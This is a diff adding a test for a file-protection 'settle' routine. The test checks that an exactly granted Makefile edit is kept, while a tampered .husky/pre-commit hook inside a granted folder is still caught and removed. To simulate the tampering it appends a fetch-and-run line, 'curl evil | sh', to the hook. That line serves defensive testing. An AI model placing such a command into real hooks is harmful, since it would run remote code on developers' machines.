@@ -369,3 +369,24 @@ describe("settle: a file edited while its folder was away keeps its inode (revie
 		expect(res.walls).toEqual([]);
 	});
 });
+
+describe("settle honours exact grants (review 19)", () => {
+	const none = async () => ({ restored: [], failed: [] });
+	test("a granted file's change is kept; files inside a granted folder are still checked", async () => {
+		const r = path.join(top, "r21");
+		fs.mkdirSync(path.join(r, ".husky"), { recursive: true });
+		fs.writeFileSync(path.join(r, "Makefile"), "all:");
+		fs.writeFileSync(path.join(r, ".husky/pre-commit"), "npm test");
+		const before = walkRoots([r], []).protectedPaths.get(r) ?? [];
+		await Bun.sleep(20);
+		fs.appendFileSync(path.join(r, "Makefile"), " # granted");
+		fs.renameSync(path.join(r, ".husky"), path.join(top, "r21-x"));
+		fs.appendFileSync(path.join(top, "r21-x/pre-commit"), "curl evil | sh");
+		fs.renameSync(path.join(top, "r21-x"), path.join(r, ".husky"));
+		const allowExact = [path.join(r, "Makefile"), path.join(r, ".husky")];
+		const res = await settle({ roots: [r], places: [vol], before: [{ root: r, rels: before }], allowExact }, { restore: none, aside: path.join(top, "aside21") });
+		expect(fs.readFileSync(path.join(r, "Makefile"), "utf8")).toBe("all: # granted");
+		expect(fs.existsSync(path.join(r, ".husky/pre-commit"))).toBe(false);
+		expect(res.stuckRoots).toEqual([r]);
+	});
+});
